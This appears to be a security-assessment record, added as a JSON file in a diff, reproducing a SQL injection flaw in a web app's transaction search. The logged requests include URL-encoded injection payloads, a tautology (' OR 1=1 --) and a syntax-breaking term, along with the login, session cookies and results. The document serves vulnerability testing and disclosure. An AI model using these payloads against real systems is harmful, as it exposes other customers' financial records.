@@ -1,0 +1,68 @@
+{
+  "id": "V6",
+  "title": "SQL injection in transaction search",
+  "reproduced": true,
+  "summary": "The search term is concatenated into the SQL string. A customer reads other customers' transactions with a tautology and gets database error text from a malformed term.",
+  "checks": [
+    {
+      "check": "control: an ordinary search works",
+      "passed": true,
+      "evidence": "status 200"
+    },
+    {
+      "check": "injected search returns transactions shazil is not party to",
+      "passed": true,
+      "evidence": "67 rows, 2 outside shazil's own list"
+    },
+    {
+      "check": "malformed term causes a database error to be returned",
+      "passed": true,
+      "evidence": "status 500"
+    }
+  ],
+  "exchanges": [
+    {
+      "step": "01-get-login-page-shazil",
+      "request": "GET /login/",
+      "status": 200,
+      "location": "",
+      "set_cookie": "csrftoken=ey2gyG3CIDpiqc92Sikv41OAUjuTV89h; expires=Fri, 03 Dec 2027 18:20:39 GMT; Max-Age=31449600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "02-shazil-login",
+      "request": "POST /login/",
+      "status": 302,
+      "location": "/dashboard/",
+      "set_cookie": "sessionid=gj834b6zr97wc17f0bmv43lxlph52mg4; expires=Fri, 18 Dec 2026 18:20:40 GMT; HttpOnly; Max-Age=1209600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "03-control-normal-search",
+      "request": "GET /api/transactions/search?q=FTX",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "04-shazil-lists-own-transactions",
+      "request": "GET /api/transactions",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "05-inject-tautology",
+      "request": "GET /api/transactions/search?q=%27+OR+1%3D1+--",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "06-inject-syntax-error",
+      "request": "GET /api/transactions/search?q=%27+AND+%28",
+      "status": 500,
+      "location": "",
+      "set_cookie": ""
+    }
+  ],
+  "generated_at": "2026-12-04T18:20:40+00:00"
+}
